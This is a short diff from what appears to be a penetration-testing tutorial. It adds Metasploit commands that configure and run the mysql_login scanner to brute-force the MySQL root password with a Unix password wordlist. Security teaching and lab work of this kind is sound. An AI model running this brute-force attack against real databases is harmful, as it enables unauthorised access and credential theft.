@@ -13,4 +13,7 @@ We can also perform a brute force attack to identify available credentials.
 msf>search mysql_login
 msf>use auxiliary/scanner/mysql/mysql_login
 msf>set USERNAME root
-msf>
+msf>set PASS_FILE /usr/share/metasploit-framework/data/wordlist/unix_passwords.txt
+msf>set VERBOSE false
+msf>set STOP_ON_SUCCESS true
+msf>run
